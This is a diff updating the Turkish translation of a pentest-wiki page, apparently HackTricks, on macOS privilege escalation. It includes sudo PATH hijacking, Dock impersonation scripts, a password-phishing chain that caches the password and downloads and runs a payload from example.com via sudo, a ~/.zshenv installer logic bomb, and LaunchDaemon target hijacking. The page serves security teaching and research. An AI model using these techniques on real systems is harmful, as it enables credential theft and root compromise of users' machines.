@@ -1,32 +1,32 @@
-# macOS Yetki Yükseltme
+# <span class="translation-source-anchor" id="macos-privilege-escalation"></span>macOS Ayrıcalık Yükseltme
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## TCC Yetki Yükseltme
+## <span class="translation-source-anchor" id="tcc-privilege-escalation"></span>TCC Ayrıcalık Yükseltme
 
-TCC yetki yükseltme hakkında bilgi arıyorsanız şuraya gidin:
+TCC ayrıcalık yükseltme hakkında bilgi arıyorsanız şuraya gidin:
 
 
 {{#ref}}
 macos-security-protections/macos-tcc/
 {{#endref}}
 
-## Linux Yetki Yükseltme
+## <span class="translation-source-anchor" id="linux-privesc"></span>Linux Ayrıcalık Yükseltme
 
-Linux veya diğer Unix benzeri sistemleri etkileyen birçok yetki yükseltme tekniği macOS için de geçerlidir. Şuraya bakın:
+Linux'u veya Unix benzeri diğer sistemleri etkileyen birçok ayrıcalık yükseltme tekniği macOS için de geçerlidir. Bkz.:
 
 
 {{#ref}}
 ../../linux-hardening/linux-basics/linux-privilege-escalation/README.md
 {{#endref}}
 
-## Kullanıcı Etkileşimi
+## <span class="translation-source-anchor" id="user-interaction"></span>Kullanıcı Etkileşimi
 
-### Sudo Hijacking
+### <span class="translation-source-anchor" id="sudo-hijacking"></span>Sudo'yu Ele Geçirme
 
-Orijinal [Sudo Hijacking tekniğini Linux Yetki Yükseltme gönderisinde](../../linux-hardening/linux-basics/linux-privilege-escalation/index.html#sudo-hijacking) bulabilirsiniz.
+Orijinal [Sudo Hijacking tekniğini Linux Ayrıcalık Yükseltme yazısında bulabilirsiniz](../../linux-hardening/linux-basics/linux-privilege-escalation/index.html#sudo-hijacking).
 
-Ancak macOS, kullanıcı **`sudo`** çalıştırdığında kullanıcının **`PATH`** değerini **korur**. Bu, saldırıyı gerçekleştirmenin başka bir yolunun, kurbanın **sudo çalıştırırken** yürütmeye devam edeceği diğer **binary'leri ele geçirmek** olduğu anlamına gelir:
+Ancak macOS, kullanıcı **`sudo`** komutunu çalıştırdığında kullanıcının **`PATH`** değerini **korur** . Bu da, bu saldırıyı gerçekleştirmenin başka bir yolunun, kurbanın **sudo çalıştırırken** yine de çalıştıracağı diğer ikili dosyaları **ele geçirmek** olduğu anlamına gelir:
 
 ```bash
 # Let's hijack ls in /opt/homebrew/bin, as this is usually already in the users PATH
@@ -43,20 +43,20 @@ chmod +x /opt/homebrew/bin/ls
 sudo ls
 ```
 
-Bir kullanıcının terminal kullandığında **Homebrew yüklü olma olasılığının çok yüksek** olduğunu unutmayın. Bu nedenle **`/opt/homebrew/bin`** içindeki binary’leri hijack etmek mümkündür.
+Terminal kullanan bir kullanıcının büyük olasılıkla **Homebrew'ü yüklemiş** olacağını unutmayın. Bu nedenle **`/opt/homebrew/bin`** içindeki ikili dosyaları ele geçirmek mümkündür.
 
-### Dock Impersonation
+### <span class="translation-source-anchor" id="dock-impersonation"></span>Dock'ta Taklitçilik
 
-Biraz **social engineering** kullanarak Dock’ta örneğin **Google Chrome’u taklit edebilir** ve aslında kendi script’inizi çalıştırabilirsiniz:
+Biraz **sosyal mühendislik** kullanarak Dock'ta örneğin Google Chrome gibi **başka bir uygulamanın kimliğine bürünebilir** ve aslında kendi betiğinizi çalıştırabilirsiniz:
 
 {{#tabs}}
 {{#tab name="Chrome Impersonation"}}
 Bazı öneriler:
 
-- Dock’ta Chrome olup olmadığını kontrol edin; varsa bu girdiyi **kaldırın** ve **fake** **Chrome girdisini Dock dizisinde aynı konuma ekleyin**.
+- Dock'ta Chrome olup olmadığını kontrol edin; varsa bu girdiyi **kaldırın** ve **Dock dizisinde aynı konuma** **sahte** **Chrome girdisini ekleyin** .
 
 <details>
-<summary>Chrome Dock impersonation script</summary>
+<summary>Chrome Dock taklit etme betiği</summary>
 
 ```bash
 #!/bin/sh
@@ -135,11 +135,11 @@ killall Dock
 {{#tab name="Finder Impersonation"}}
 Bazı öneriler:
 
-- **Finder'ı Dock'tan kaldıramazsınız**, bu yüzden onu Dock'a ekleyecekseniz sahte Finder'ı gerçek olanın hemen yanına koyabilirsiniz. Bunun için **sahte Finder girdisini Dock dizisinin başına eklemeniz** gerekir.
-- Başka bir seçenek de onu Dock'a yerleştirmeyip yalnızca açmaktır; "Finder'ın Finder'ı denetlemek istemesi" o kadar da tuhaf değil.
-- Korkunç bir kutu göstererek parola sormadan **root yetkilerini elde etmenin** başka bir yolu, Finder'a ayrıcalıklı bir işlem gerçekleştirmek için gerçekten parola sordurmaktır:
-  - Finder'dan **`/etc/pam.d`** dizinine yeni bir **`sudo`** dosyası kopyalamasını isteyin (Parola isteyen istemde "Finder sudo dosyasını kopyalamak istiyor" yazacaktır.)
-  - Finder'dan yeni bir **Authorization Plugin** kopyalamasını isteyin (Dosya adını kontrol ederek parola isteyen istemde "Finder Finder.bundle dosyasını kopyalamak istiyor" yazmasını sağlayabilirsiniz.)
+- **Finder'ı Dock'tan kaldıramazsınız**; bu nedenle Dock'a ekleyecekseniz sahte Finder'ı gerçeğinin hemen yanına koyabilirsiniz. Bunun için **sahte Finder girdisini Dock dizisinin başına eklemeniz** gerekir.
+- Başka bir seçenek de onu Dock'a yerleştirmeyip yalnızca açmaktır; "Finder'ın Finder'ı denetlemek istemesi" o kadar da tuhaf değildir.
+- Korkunç bir kutu göstererek parola sormadan **root yetkisine yükseltmenin** başka bir yolu, Finder'ın ayrıcalıklı bir işlemi gerçekleştirmek için gerçekten parola sormasını sağlamaktır:
+  - Finder'dan **`/etc/pam.d`** konumuna yeni bir **`sudo`** dosyası kopyalamasını isteyin (Parola isteyen istemde "Finder sudo'yu kopyalamak istiyor" yazacaktır.)
+  - Finder'dan yeni bir **Yetkilendirme Eklentisi** kopyalamasını isteyin (Dosya adını kontrol ederek parola isteyen istemde "Finder Finder.bundle'ı kopyalamak istiyor" yazmasını sağlayabilirsiniz.)
 
 <details>
 <summary>Finder Dock taklit etme betiği</summary>
@@ -219,15 +219,15 @@ killall Dock
 {{#endtab}}
 {{#endtabs}}
 
-### Parola istemi phishing'i + sudo yeniden kullanımı
+### <span class="translation-source-anchor" id="password-prompt-phishing--sudo-reuse"></span>Parola istemi kimlik avı + sudo'nun yeniden kullanılması
 
-Malware, **sudo yetkisine sahip bir parolayı ele geçirmek** ve programatik olarak yeniden kullanmak için sık sık kullanıcı etkileşiminden yararlanır. Yaygın bir akış:
+Kötü amaçlı yazılımlar, **sudo yetkili bir parolayı ele geçirmek** ve bu parolayı programatik olarak yeniden kullanmak için sık sık kullanıcı etkileşiminden yararlanır. Yaygın bir akış:
 
-1. `whoami` ile oturum açmış kullanıcıyı belirleyin.
-2. `dscl . -authonly "$user" "$pw"` başarı döndürene kadar **parola istemlerini döngüye alın**.
-3. Kimlik bilgisini önbelleğe alın (ör. `/tmp/.pass`) ve ayrıcalıklı işlemleri `sudo -S` ile gerçekleştirin (parolayı stdin üzerinden iletin).
+1. Oturum açmış kullanıcıyı `whoami` ile belirleyin.
+2. `dscl . -authonly "$user" "$pw"` başarı döndürene kadar **parola istemlerini yineleyin** .
+3. Kimlik bilgisini önbelleğe alın (ör. `/tmp/.pass`) ve ayrıcalıklı işlemleri `sudo -S` ile (parola stdin üzerinden) gerçekleştirin.
 
-Örnek minimal zincir:
+En basit örnek zincir:
 
 ```bash
 user=$(whoami)
@@ -240,19 +240,19 @@ curl -o /tmp/update https://example.com/update
 printf '%s\n' "$pw" | sudo -S xattr -c /tmp/update && chmod +x /tmp/update && /tmp/update
 ```
 
-Çalınan parola daha sonra **`xattr -c` ile Gatekeeper karantinasını kaldırmak**, LaunchDaemons veya diğer ayrıcalıklı dosyaları kopyalamak ve ek aşamaları etkileşim olmadan çalıştırmak için yeniden kullanılabilir.<sup>[[1]](#references)</sup>
+Çalınan parola daha sonra **Gatekeeper karantinasını `xattr -c` ile kaldırmak**, LaunchDaemon'ları veya diğer ayrıcalıklı dosyaları kopyalamak ve ek aşamaları etkileşimsiz olarak çalıştırmak için yeniden kullanılabilir.<sup>[[1]](#references)</sup>
 
-#### Yakalanan parolaları PAM üzerinden doğrulama
+#### <span class="translation-source-anchor" id="validating-captured-passwords-through-pam"></span>Ele geçirilen parolaları PAM üzerinden doğrulama
 
-Yerel görünümlü, güvenli bir metin istemi aday hesap parolasını toplayabilir ve `dscl`, `security` veya `osascript` başlatmak yerine bunu süreç içinde PAM aracılığıyla doğrulayabilir. Çağıran taraf `pam_start` ile bir PAM işlemi başlatır, bir conversation callback aracılığıyla aday parolayı iletir, `pam_authenticate` çağrısını yapar ve işlemi `pam_end` ile sonlandırır. Doğrulama başarısız olursa parola alanına geri dönülebilir; başarılı olursa ayrı bir doğrulama süreci başlatmadan parolanın doğruluğu teyit edilir. PAM kimlik doğrulaması tek başına çağıran tarafa **ayrıcalık kazandırmaz** veya ayrıcalıklı işlemlere izin vermez.<sup>[[9]](#references)[[10]](#references)</sup>
+Yerel görünümlü, güvenli metin girişli bir istem, aday hesap parolasını toplayıp `dscl`, `security` veya `osascript` başlatmak yerine bunu işlem içinde PAM aracılığıyla doğrulayabilir. Çağıran taraf `pam_start` ile bir PAM işlemi başlatır, bir konuşma geri çağırımı aracılığıyla aday parolayı sağlar, `pam_authenticate` işlevini çağırır ve işlemi `pam_end` ile sonlandırır. Başarısız bir denetim, parola alanına geri dönülmesini sağlayabilir; başarılı bir denetim ise ayrı bir doğrulama süreci başlatmadan parolayı doğrular. Tek başına PAM kimlik doğrulaması, çağırana **ayrıcalık kazandırmaz** veya ayrıcalıklı işlemlere izin vermez.<sup>[[9]](#references)[[10]](#references)</sup>
 
-Giriş parolası ile Keychain parolası eşleşiyorsa yakalanan parola, mevcut Keychain parolasını gerektiren işlemlerde de kullanılabilir; bkz. [Keychain ACL ve partition-list kısıtlamaları](../macos-red-teaming/macos-keychain.md).<sup>[[10]](#references)</sup>
+Giriş parolasıyla Anahtar Zinciri parolası eşleşiyorsa ele geçirilen parola, geçerli Anahtar Zinciri parolasını gerektiren işlemler için de kullanılabilir; bkz. [Anahtar Zinciri ACL'si ve bölüm listesi kısıtlamaları](../macos-red-teaming/macos-keychain.md).<sup>[[10]](#references)</sup>
 
-## Daha yeni macOS'e özgü vektörler (2023–2026)
+## <span class="translation-source-anchor" id="newer-macos-specific-vectors-20232026"></span>Daha yeni macOS'a özgü vektörler (2023–2026)
 
-### Kullanımdan kaldırılan `AuthorizationExecuteWithPrivileges` hâlâ kullanılabilir
+### <span class="translation-source-anchor" id="deprecated-authorizationexecutewithprivileges-still-usable"></span>Kullanımdan kaldırılmış `AuthorizationExecuteWithPrivileges` hâlâ kullanılabiliyor
 
-`AuthorizationExecuteWithPrivileges`, 10.7'de kullanımdan kaldırıldı ancak **Sonoma/Sequoia'da hâlâ çalışıyor**. Birçok ticari güncelleyici, güvenilmeyen bir yol ile `/usr/libexec/security_authtrampoline` çağırır. Hedef binary kullanıcı tarafından yazılabiliyorsa bir trojan yerleştirip meşru istemden yararlanabilirsiniz:
+`AuthorizationExecuteWithPrivileges`, 10.7 sürümünde kullanımdan kaldırıldı ancak **Sonoma/Sequoia'da hâlâ çalışıyor**. Birçok ticari güncelleyici, güvenilmeyen bir yol ile `/usr/libexec/security_authtrampoline` programını çağırır. Hedef ikili dosya kullanıcı tarafından yazılabiliyorsa bir Truva atı yerleştirip meşru istemden yararlanabilirsiniz:
 
 ```bash
 # find vulnerable helper calls
@@ -264,14 +264,14 @@ chmod +x /Users/me/Library/Application\ Support/Target/helper
 # when the app updates, the root prompt spawns your payload
 ```
 
-Yukarıdaki **masquerading tricks** ile birleştirerek inandırıcı bir parola penceresi sunun.
+İnandırıcı bir parola iletişim kutusu sunmak için yukarıdaki **kılık değiştirme numaralarını** birleştirin.
 
 
-### Privileged helper / XPC triage
+### <span class="translation-source-anchor" id="privileged-helper--xpc-triage"></span>Ayrıcalıklı yardımcı program / XPC incelemesi
 
-Modern üçüncü taraf macOS privesc açıklarının çoğu aynı kalıbı izler: **root LaunchDaemon**, **`/Library/PrivilegedHelperTools`** içinden bir **Mach/XPC service** sunar; ardından helper ya **client'ı doğrulamaz**, doğrulamayı **çok geç yapar** (PID race) ya da **user-controlled path/script** kullanan bir **root method** sunar. VPN client'ları, game launcher'lar ve updater'lardaki yakın tarihli birçok helper bug'ının arkasında bu bug sınıfı vardır.<sup>[[2]](#references)</sup>
+Modern üçüncü taraf macOS ayrıcalık yükseltme açıklarının çoğu aynı düzeni izler: Bir **root LaunchDaemon** , **Mach/XPC hizmetini** **`/Library/PrivilegedHelperTools`** konumundan sunar; ardından yardımcı program ya istemciyi **doğrulamaz**, ya da istemciyi **çok geç** doğrular (PID yarışı) veya **kullanıcı denetimindeki bir yol/dosyayı** kullanan bir **root yöntemi** sunar. VPN istemcileri, oyun başlatıcıları ve güncelleyicilerdeki yakın tarihli birçok yardımcı program hatasının arkasında bu hata sınıfı vardır.<sup>[[2]](#references)</sup>
 
-Hızlı triage kontrol listesi:
+Hızlı ön inceleme kontrol listesi:
 
 ```bash
 ls -l /Library/PrivilegedHelperTools /Library/LaunchDaemons
@@ -283,19 +283,19 @@ for f in /Library/PrivilegedHelperTools/*; do
 done
 ```
 
-Özellikle şu özelliklere sahip helper'lara dikkat edin:
+Şu özelliklere sahip yardımcı programlara özellikle dikkat edin:
 
-- job `launchd` içinde yüklü kaldığı için **uninstall işleminden sonra** istekleri kabul etmeye devam etmeleri
-- script'leri çalıştırmaları veya yapılandırmayı **`/Applications/...`** ya da root olmayan kullanıcıların yazabildiği başka yollardan okumaları
-- raceable olabilecek **PID tabanlı** veya yalnızca **bundle-id** kullanan peer doğrulamasına güvenmeleri
+- iş, `launchd` içinde yüklü kalmış olduğundan **kaldırma işleminden sonra da** istekleri kabul etmeyi sürdürür
+- betikleri **`/Applications/...`** konumundan veya root olmayan kullanıcıların yazabildiği diğer yollardan çalıştırır ya da yapılandırma okur
+- yarış koşullarına açık olabilecek **PID tabanlı** veya yalnızca **paket kimliğine dayalı** eş doğrulamasına güvenir
 
-Helper authorization bug'ları hakkında daha fazla bilgi için [bu sayfayı](macos-proces-abuse/macos-ipc-inter-process-communication/macos-xpc/macos-xpc-authorization.md) inceleyin.
+Yardımcı yetkilendirme hataları hakkında daha fazla ayrıntı için [bu sayfaya](macos-proces-abuse/macos-ipc-inter-process-communication/macos-xpc/macos-xpc-authorization.md) göz atın.
 
-### PackageKit script ortamı mirası (CVE-2024-27822)
+### <span class="translation-source-anchor" id="packagekit-script-environment-inheritance-cve-2024-27822"></span>PackageKit betik ortamı devralma (CVE-2024-27822)
 
-Apple **Sonoma 14.5**, **Ventura 13.6.7** ve **Monterey 12.7.5** sürümlerinde düzeltme yapana kadar, kullanıcı tarafından başlatılan **`Installer.app`** / **`PackageKit.framework`** kurulumları, **PKG script'lerini root olarak mevcut kullanıcının ortamında** çalıştırabiliyordu. Bu, **`#!/bin/zsh`** kullanan bir paketin, kurban paketi yüklerken saldırganın **`~/.zshenv`** dosyasını yükleyip root olarak çalıştırabileceği anlamına gelir.<sup>[[3]](#references)</sup>
+Apple bunu **Sonoma 14.5**, **Ventura 13.6.7** ve **Monterey 12.7.5** sürümlerinde düzeltene kadar, kullanıcının başlattığı yüklemeler, **`Installer.app`** / **`PackageKit.framework`** aracılığıyla **geçerli kullanıcının ortamında root olarak PKG betiklerini çalıştırabiliyordu**. Bu, **`#!/bin/zsh`** kullanan bir paketin saldırganın **`~/.zshenv`** dosyasını yükleyip kurban paketi yüklediğinde bunu **root** olarak çalıştırabileceği anlamına gelir.<sup>[[3]](#references)</sup>
 
-Bu durum, bir **logic bomb** olarak özellikle ilgi çekicidir: Kullanıcı hesabında bir foothold ve yazılabilir bir shell başlangıç dosyası bulundurmanız yeterlidir; ardından kullanıcının zsh tabanlı herhangi bir güvenlik açığı bulunan installer'ı çalıştırmasını beklersiniz. Bu durum genellikle **MDM/Munki** dağıtımları için geçerli değildir; çünkü bunlar root kullanıcısının ortamında çalışır.<sup>[[3]](#references)</sup>
+Bu durum, özellikle bir **mantık bombası** olarak ilgi çekicidir: Kullanıcının hesabında bir başlangıç noktası ve yazılabilir bir kabuk başlangıç dosyası edinmeniz yeterlidir; ardından kullanıcının **zsh tabanlı** savunmasız bir yükleyiciyi çalıştırmasını beklersiniz. Bu, **MDM/Munki** dağıtımları için genellikle **geçerli değildir** , çünkü bunlar root kullanıcısının ortamında çalışır.<sup>[[3]](#references)</sup>
 
 ```bash
 # inspect a vendor pkg for shell-based install scripts
@@ -307,20 +307,20 @@ rg -n '^#!/bin/(zsh|bash)' /tmp/target-pkg
 echo 'id > /tmp/pkg-root' >> ~/.zshenv
 ```
 
-Daha derinlemesine installer-özel kötüye kullanım örnekleri için [bu sayfaya](macos-files-folders-and-binaries/macos-installers-abuse.md) da göz atın.
+Yükleyicilere özgü istismarlar hakkında daha ayrıntılı bilgi için [bu sayfaya](macos-files-folders-and-binaries/macos-installers-abuse.md) da göz atın.
 
-### `.localized` aracılığıyla installer hedef çakışması
+### <span class="translation-source-anchor" id="installer-destination-collision-via-localized"></span>`.localized` aracılığıyla yükleyici hedef çakışması
 
-Bazı üçüncü taraf installer’lar, yürütülebilir dosyasına `/Applications/Target.app` içinde sabit bir yolla başvurulan bir root LaunchDaemon kaydeder. Bir saldırgan bu bundle’ı önce **farklı bir bundle identifier** ile oluşturabiliyorsa Installer sahte bundle’ı koruyup gerçek uygulamayı `/Applications/Target.localized/Target.app` konumuna yerleştirebilir. Daemon yine de özgün yolu işaret eder. Bu nedenle, sahte bundle içindeki saldırgan denetimindeki bir yürütülebilir dosya daha sonra root olarak çalıştırılabilir.<sup>[[8]](#references)</sup>
+Bazı üçüncü taraf yükleyiciler, yürütülebilir dosyası `/Applications/Target.app` içindeki sabit bir yolla belirtilen bir root LaunchDaemon kaydeder. Bir saldırgan bu paket dizinini önce **farklı bir paket tanımlayıcısıyla** oluşturabilirse Installer sahte paketi koruyup gerçek uygulamayı `/Applications/Target.localized/Target.app` konumuna yerleştirebilir. Arka plan programı yine de özgün yolu gösterir. Böylece sahte paket içindeki saldırgan denetimindeki bir yürütülebilir dosya daha sonra root olarak çalışabilir.<sup>[[8]](#references)</sup>
 
 Önemli ön koşullar şunlardır:<sup>[[8]](#references)</sup>
 
 1. Saldırgan beklenen uygulama yolunu oluşturabilir veya denetleyebilir.
-2. Paket çakışan bundle’ı kaldırmaz.
-3. Ayrıcalıklı iş, bu bundle içinde sabit kodlanmış bir yol kullanır.
-4. Kullanıcı veya bir MDM iş akışı paketi yükler ve işi kaydeder.
+2. Paket, çakışan paketi kaldırmaz.
+3. Ayrıcalıklı iş, bu paket içindeki sabit kodlanmış bir yolu kullanır.
+4. Kullanıcı veya bir MDM iş akışı paketi yükleyip işi kaydeder.
 
-Yeri değiştirilmiş bundle’ları bulun ve ardından sonraki bölümdeki enumeration döngüsüyle LaunchDaemon hedeflerini inceleyin:<sup>[[8]](#references)</sup>
+Yeri değiştirilen paket dizinlerini arayın, ardından sonraki bölümdeki numaralandırma döngüsüyle LaunchDaemon hedeflerini inceleyin:<sup>[[8]](#references)</sup>
 
 ```bash
 find /Applications -type d -name '*.localized' -prune -print
@@ -329,13 +329,13 @@ for app in /Applications/*.app; do
 done
 ```
 
-Daha güvenli bir yükleyici, bundle'ın son konumunu çözümler ve ayrıcalıklı yürütülebilir dosyaları `/Library/PrivilegedHelperTools` gibi root sahipliğindeki bir konumda tutar. Ayrıca job'u kaydetmeden veya başlatmadan önce sahipliği ve code signing'i doğrulamalıdır.<sup>[[8]](#references)</sup>
+Daha güvenli bir yükleyici, paketin son konumunu belirler ve ayrıcalıklı yürütülebilir dosyaları `/Library/PrivilegedHelperTools` gibi root sahipliğindeki bir konumda tutar. Ayrıca işi kaydetmeden veya başlatmadan önce sahipliği ve kod imzasını doğrulamalıdır.<sup>[[8]](#references)</sup>
 
-### Yazılabilir LaunchDaemon hedefini ele geçirme
+### <span class="translation-source-anchor" id="writable-launchdaemon-target-hijack"></span>Yazılabilir LaunchDaemon hedefinin ele geçirilmesi
 
-Bir LaunchDaemon plist'i root sahipliğinde olabilirken `Program` veya ilk `ProgramArguments` girdisi kullanıcı tarafından yazılabilir bir dizine işaret ediyor olabilir. Yalnızca yürütülebilir dosyanın izinlerini değil, **yolun tamamını** kontrol edin. Üst dizin yazılabilirse saldırgan, root sahipliğindeki yürütülebilir dosyayı yeniden adlandırıp aynı yola bir ikame dosya oluşturabilir. Job bir sonraki başlatıldığında ikame dosya root olarak çalışır. Yeniden başlatma veya olağan bir servis yeniden başlatması yeterlidir. Saldırganın system domain'de `launchctl bootstrap` çalıştırma iznine ihtiyacı yoktur.<sup>[[7]](#references)</sup>
+Bir LaunchDaemon plist dosyasının sahibi root olabilir; ancak `Program` veya `ProgramArguments` içindeki ilk girdi, kullanıcının yazabildiği bir dizine işaret edebilir. Yalnızca yürütülebilir dosyanın izinlerini değil, **yolun tamamını** denetleyin. Üst dizin yazılabiliyorsa saldırgan root sahipliğindeki bir yürütülebilir dosyanın adını değiştirip aynı yola yenisini koyabilir. Yeni dosya, iş bir sonraki kez başladığında root olarak çalışır. Yeniden başlatma veya normal bir hizmet yeniden başlatması yeterlidir. Saldırganın sistem etki alanında `launchctl bootstrap` komutunu çalıştırmak için izne ihtiyacı yoktur.<sup>[[7]](#references)</sup>
 
-Önce her hedefi ve doğrudan üst dizinini listeleyin:<sup>[[7]](#references)</sup>
+Önce her hedefi ve onun doğrudan üst dizinini listeleyin:<sup>[[7]](#references)</sup>
 
 ```bash
 for p in /Library/LaunchDaemons/*.plist; do
@@ -348,7 +348,7 @@ for p in /Library/LaunchDaemons/*.plist; do
 done
 ```
 
-Dosya veya üst dizini yazılabilir olduğunda, özgün binary'yi koruyun ve yolu çalıştırılabilir bir payload ile değiştirin. Ardından önceden yüklenmiş daemon'ın yeniden başlamasını bekleyin.<sup>[[7]](#references)</sup>
+Dosya veya üst dizini yazılabilir durumdaysa özgün ikili dosyayı koruyun ve yolu yürütülebilir bir yükle değiştirin. Ardından önceden yüklenmiş arka plan hizmetinin yeniden başlamasını bekleyin.<sup>[[7]](#references)</sup>
 
 ```bash
 target=/path/from/the/plist
@@ -357,9 +357,9 @@ cp /tmp/payload "$target"
 chmod 755 "$target"
 ```
 
-### XNU SMR credential-pointer race (CVE-2025-24118)
+### <span class="translation-source-anchor" id="xnu-smr-credential-pointer-race-cve-2025-24118"></span>XNU SMR kimlik bilgisi işaretçisi yarışı (CVE-2025-24118)
 
-Savunmasız `kauth_cred_proc_update` yolu, SMR okuyucuları işaretçiyi kilit kullanmadan yüklerken `proc_ro.p_ucred` değerini atomik olmayan `zalloc_ro_mut` API'siyle güncelliyordu. Herkese açık tetikleyici, özel olarak hazırlanmış bir setgid binary kullanır. Bir thread gerçek ve etkin grup kimlikleri arasında geçiş yaparken başka bir thread, `getgid()` gibi bir syscall'a tekrar tekrar girer.<sup>[[4]](#references)</sup>
+Güvenlik açığı bulunan `kauth_cred_proc_update` yolu, SMR okuyucuları işaretçiyi kilit kullanmadan yüklerken `proc_ro.p_ucred` değerini atomik olmayan `zalloc_ro_mut` API'siyle güncelliyordu. Herkese açık tetikleyici, özel olarak hazırlanmış bir setgid ikili dosyası kullanır. Bir iş parçacığı gerçek ve etkin grup kimlikleri arasında geçiş yaparken, başka bir iş parçacığı `getgid()` gibi bir sistem çağrısını tekrar tekrar gerçekleştirir.<sup>[[4]](#references)</sup>
 
 ```c
 // Writer thread inside a setgid binary
@@ -371,35 +371,35 @@ while (1) {
 while (1) observed_gid = getgid();
 ```
 
-Bunu hazır bir root exploit olarak değil, **race primitive** olarak değerlendirin. Yayımlanan PoC, parçalanmış bir kimlik bilgisi işaretçisini gösteriyor. Genellikle kernel panic ile sonuçlanıyor. Araştırmacı bozulmayı yalnızca Intel üzerinde yeniden üretti ve ortaya çıkan credential object üzerinde deterministik kontrol sağlayamadı. Apple, macOS 15.3'te güncellemeyi atomik bir pointer exchange olarak değiştirdi.<sup>[[4]](#references)</sup>
+Bunu, kullanıma hazır bir root açığı olarak değil, bir **yarış ilkel öğesi** olarak değerlendirin. Yayımlanan PoC, parçalanmış bir kimlik bilgisi işaretçisini gösterir. Genellikle çekirdek paniğiyle sonuçlanır. Araştırmacı bozulmayı yalnızca Intel'de yeniden üretebildi ve ortaya çıkan kimlik bilgisi nesnesi üzerinde deterministik denetim sağlamadı. Apple, macOS 15.3'te güncellemeyi atomik bir işaretçi değişimiyle değiştirdi.<sup>[[4]](#references)</sup>
 
-### Migration Assistant üzerinden SIP bypass ("Migraine", CVE-2023-32369)
+### <span class="translation-source-anchor" id="sip-bypass-via-migration-assistant-migraine-cve-2023-32369"></span>Migration Assistant üzerinden SIP atlatma ("Migraine", CVE-2023-32369)
 
-Root erişiminiz olsa bile SIP, sistem konumlarına yazmayı engeller. **Migraine** hatası, Migration Assistant yetkisi `com.apple.rootless.install.heritable`'ı kötüye kullanarak SIP bypass yetkisini devralan bir child process başlatır ve korumalı yolların (ör. `/System/Library/LaunchDaemons`) üzerine yazar.<sup>[[5]](#references)</sup> Saldırı zinciri:
+Root erişiminiz olsa bile SIP, sistem konumlarına yazılmasını engeller. **Migraine** açığı, SIP atlatma yetkisini devralan ve korumalı yolların üzerine yazan (ör. `/System/Library/LaunchDaemons`) bir alt süreç başlatmak için Migration Assistant yetkisi `com.apple.rootless.install.heritable`'ı kötüye kullanır.<sup>[[5]](#references)</sup> Zincir:
 
 1. Çalışan bir sistemde root erişimi elde edin.
-2. Saldırganın denetimindeki bir binary'yi çalıştırmak için `systemmigrationd`'i hazırlanmış bir durumla tetikleyin.
-3. SIP tarafından korunan dosyalara yama uygulamak için devralınan yetkiyi kullanın; bu değişiklikler yeniden başlatmadan sonra da kalıcı olur.
+2. Saldırganın denetimindeki bir ikili dosyayı çalıştırması için `systemmigrationd` sürecini hazırlanmış durumla tetikleyin.
+3. SIP tarafından korunan dosyalara yama uygulamak için devralınan yetkiyi kullanın; bu değişiklikler yeniden başlatmadan sonra da kalır.
 
-### NSPredicate/XPC expression smuggling (CVE-2023-23530/23531 hata sınıfı)
+### <span class="translation-source-anchor" id="nspredicatexpc-expression-smuggling-cve-2023-2353023531-bug-class"></span>NSPredicate/XPC ifade kaçakçılığı (CVE-2023-23530/23531 hata sınıfı)
 
-Birden fazla Apple daemon'ı XPC üzerinden **NSPredicate** nesnelerini kabul ediyor ve yalnızca saldırganın kontrolündeki `expressionType` alanını doğruluyor. Keyfi selector'ları değerlendiren bir predicate hazırlayarak **root/system XPC servislerinde kod yürütme** sağlayabilirsiniz (ör. `coreduetd`, `contextstored`). İlk uygulama sandbox escape'i ile birleştirildiğinde, bu **kullanıcıya istem gösterilmeden privilege escalation** sağlar. Predicate'leri deserialize eden ve sağlam bir visitor kullanmayan XPC endpoint'lerini araştırın.<sup>[[6]](#references)</sup>
+Birden fazla Apple arka plan hizmeti, XPC üzerinden **NSPredicate** nesnelerini kabul eder ve saldırganın denetimindeki yalnızca `expressionType` alanını doğrular. Keyfi seçicileri değerlendiren bir koşul oluşturarak **root/sistem XPC hizmetlerinde kod yürütme** elde edebilirsiniz (ör. `coreduetd`, `contextstored`). İlk uygulama korumalı alanı kaçışıyla birleştirildiğinde bu, **kullanıcı istemleri olmadan ayrıcalık yükseltme** sağlar. Koşulların serisini kaldıran ve sağlam bir ziyaretçi içermeyen XPC uç noktalarını arayın.<sup>[[6]](#references)</sup>
 
-## TCC - Root Yetki Yükseltme
+## <span class="translation-source-anchor" id="tcc---root-privilege-escalation"></span>TCC - Root Ayrıcalığı Yükseltme
 
-### CVE-2020-9771 - mount_apfs TCC bypass ve yetki yükseltme
+### <span class="translation-source-anchor" id="cve-2020-9771---mount_apfs-tcc-bypass-and-privilege-escalation"></span>CVE-2020-9771 - mount_apfs TCC atlatma ve ayrıcalık yükseltme
 
-**Herhangi bir kullanıcı** (ayrıcalıksız olanlar bile) `-o noowners` ile bir Time Machine snapshot'ı oluşturup bağlayabilir ve canlı volume'daki sahiplik denetimlerini atlatarak snapshot'taki **TÜM dosyalara erişebilir**. Gerekli tek ayrıcalık, kullanılan uygulamanın (ör. `Terminal`) **Full Disk Access** (`kTCCServiceSystemPolicyAllfiles`) yetkisine sahip olmasıdır.
+**Herhangi bir kullanıcı** (yetkisiz kullanıcılar bile) `-o noowners` ile bir Time Machine anlık görüntüsü oluşturup bağlayabilir ve canlı birimdeki sahiplik denetimlerini atlayarak bu anlık görüntüdeki **TÜM dosyalara erişebilir** . Gereken tek ayrıcalık, kullanılan uygulamanın (ör. `Terminal`) **Tam Disk Erişimi** (`kTCCServiceSystemPolicyAllfiles`) iznine sahip olmasıdır.
 
-Komutlar ve açıklamanın tamamı TCC bypasses sayfasında:
+Komutlar ve açıklamanın tamamı TCC atlatmaları sayfasında:
 
 {{#ref}}
 macos-security-protections/macos-tcc/macos-tcc-bypasses/README.md
 {{#endref}}
 
-## Hassas Bilgiler
+## <span class="translation-source-anchor" id="sensitive-information"></span>Hassas Bilgiler
 
-Bunlar yetki yükseltmek için kullanılabilir:
+Bu, ayrıcalıkları yükseltmek için kullanılabilir:
 
 
 {{#ref}}
@@ -412,13 +412,13 @@ macos-files-folders-and-binaries/macos-sensitive-locations.md
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [Pentest Partners - 2025, infostealer'ların yılı](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
-- [2] [CVE-2024-30165: macOS için AWS Client VPN Yerel Yetki Yükseltme](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
-- [3] [CVE-2024-27822: macOS PackageKit Yetki Yükseltme](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
